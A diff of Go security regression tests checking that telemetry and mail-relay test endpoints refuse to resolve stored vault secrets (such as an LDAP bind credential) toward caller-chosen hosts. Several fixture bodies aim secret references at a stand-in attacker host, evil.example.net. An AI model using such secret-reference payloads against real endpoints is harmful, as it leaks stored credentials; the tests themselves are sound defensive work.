@@ -47,7 +47,7 @@ func bearerPost(t *testing.T, f fixture, token, path, body string) (int, string)
 
 // The collector test sent the stored header, and resolved any infra secret
 // named in a header, toward whatever address the caller gave - a read-only
-// token included. A header "$ldap-bind" reached an attacker's endpoint.
+// token included. A header "${ldap-bind}" reached an attacker's endpoint.
 func TestTelemetryTestKeepsTheVaultForTheSavedCollector(t *testing.T) {
 	f := setup(t)
 	ctx := context.Background()
@@ -61,7 +61,7 @@ func TestTelemetryTestKeepsTheVaultForTheSavedCollector(t *testing.T) {
 		w.WriteHeader(http.StatusOK)
 	}))
 	t.Cleanup(srv.Close)
-	leak := `{"endpoint":"` + srv.URL + `","headers":{"X-Leak":"$ldap-bind"}}`
+	leak := `{"endpoint":"` + srv.URL + `","headers":{"X-Leak":"${ldap-bind}"}}`
 
 	// A read-only token does not fire the probe at all.
 	if code, out := bearerPost(t, f, mintReadOnly(t, f), "/api/settings/telemetry/test", leak); code != http.StatusForbidden {
@@ -104,7 +104,7 @@ func TestTelemetryTestKeepsTheVaultForTheSavedCollector(t *testing.T) {
 	}); err != nil {
 		t.Fatal(err)
 	}
-	saved := `{"endpoint":"` + srv.URL + `","headers":{"Authorization":"","X-Ref":"$ldap-bind"}}`
+	saved := `{"endpoint":"` + srv.URL + `","headers":{"Authorization":"","X-Ref":"${ldap-bind}"}}`
 	if code, out := f.call(t, "POST", "/api/settings/telemetry/test", saved, f.rootC); code != http.StatusOK {
 		t.Fatalf("saved collector: %d %s", code, out)
 	}
@@ -138,7 +138,7 @@ func TestMailRelayTestKeepsTheVaultForTheSavedRelay(t *testing.T) {
 	}
 	for _, body := range []string{
 		// A reference toward another host.
-		`{"host":"evil.example.net","port":25,"security":"none","username":"$ldap-bind","password":"x","from":"a@example.net","to":"a@example.net"}`,
+		`{"host":"evil.example.net","port":25,"security":"none","username":"${ldap-bind}","password":"x","from":"a@example.net","to":"a@example.net"}`,
 		// The stored password toward another host.
 		`{"host":"evil.example.net","port":25,"security":"none","username":"u","password":"","from":"a@example.net","to":"a@example.net"}`,
 		// The stored client secret toward another token endpoint.
